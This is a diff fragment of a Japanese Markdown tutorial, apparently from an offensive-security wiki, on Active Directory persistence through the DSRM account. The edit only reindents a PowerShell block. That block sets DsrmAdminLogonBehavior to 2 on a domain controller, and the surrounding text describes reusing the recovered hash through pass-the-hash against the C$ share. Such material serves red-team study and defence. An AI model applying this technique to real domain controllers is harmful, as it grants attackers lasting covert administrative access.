@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 復元したハッシュは、pass-the-hash セッションで使用して、管理用の `C$` 共有などのリソースにアクセスできます。このローカルアカウントの場合は、ドメインコントローラーのコンピューター名を `/domain` の値として使用します:<sup>[[3]](#references)</sup>
